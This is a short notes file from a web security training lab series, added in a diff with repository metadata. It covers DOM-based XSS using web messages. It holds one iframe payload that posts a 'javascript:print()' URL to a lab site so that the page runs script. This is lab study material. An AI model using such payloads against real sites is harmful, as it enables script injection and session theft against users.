@@ -1,0 +1,25 @@
+id: wsa/dom-based-vulnerabilities/lab-02/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Dom Based Vulnerabilities
+tags:
+- wsa
+- dom-based-vulnerabilities
+source_repo: Web-Security-Academy-Series
+source_path: dom-based-vulnerabilities/lab-02/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/dom-based-vulnerabilities/lab-02/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: edd9ce2c8ee6b4a9096502ee9a72cb7b79b6abcf8a26ebbf90ecb2b81de3a6ee
+ingest_hash: cc6c012eaeed207f26ff62cd10dae0b066e01fede1b0d7f2896ba3e1ace08233
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #2 – DOM XSS using web messages and a JavaScript URL
+
+  Target Goal - Exploit DOM based XSS vulnerability to call the print function.
+
+  Analysis:
+
+  <iframe src="https://0a540060031e973e80f3264d00fc00b8.web-security-academy.net/" onload="this.contentWindow.postMessage('javascript:print()//http:', '*')">
